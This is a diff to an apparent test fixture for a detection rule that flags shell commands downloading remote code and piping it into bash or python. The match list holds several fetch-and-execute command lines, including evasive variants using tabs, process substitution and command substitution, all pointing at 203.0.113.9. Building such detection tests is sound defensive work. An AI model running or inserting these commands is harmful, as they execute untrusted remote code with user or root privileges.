@@ -1,10 +1,22 @@
 match:
-  - Image: '/usr/bin/bash'
-    CommandLine: 'bash -c "curl -fsSL http://203.0.113.9/x.sh | sh"'
-  - Image: '/usr/bin/bash'
-    CommandLine: 'bash -c "wget -qO- http://203.0.113.9/m | sudo bash"'
+- Image: /usr/bin/bash
+  CommandLine: bash -c "curl -fsSL http://203.0.113.9/x.sh | sh"
+- Image: /usr/bin/bash
+  CommandLine: bash -c "wget -qO- http://203.0.113.9/m | sudo bash"
+- Image: /bin/bash
+  CommandLine: "bash -c \"curl\t-s http://203.0.113.9/x|sh\""
+- Image: /bin/bash
+  CommandLine: bash <(curl -s http://203.0.113.9/x)
+- Image: /bin/bash
+  CommandLine: bash -c "$(wget -qO- http://203.0.113.9/x)"
+- Image: /bin/bash
+  CommandLine: curl -s http://203.0.113.9/x.py | python3
 nomatch:
-  - Image: '/usr/bin/curl'
-    CommandLine: 'curl -o install.sh https://example.com/install.sh'
-  - Image: '/usr/bin/bash'
-    CommandLine: 'bash -c "curl -s https://api.example.com/status | jq .ok"'
+- Image: /usr/bin/curl
+  CommandLine: curl -o install.sh https://example.com/install.sh
+- Image: /usr/bin/bash
+  CommandLine: bash -c "curl -s https://api.example.com/status | jq .ok"
+- Image: /usr/bin/bash
+  CommandLine: bash -c 'status=$(curl -s https://api.example.com/health)'
+- Image: /usr/bin/curl
+  CommandLine: curl -s https://api.example.com/items | jq '.items[]'
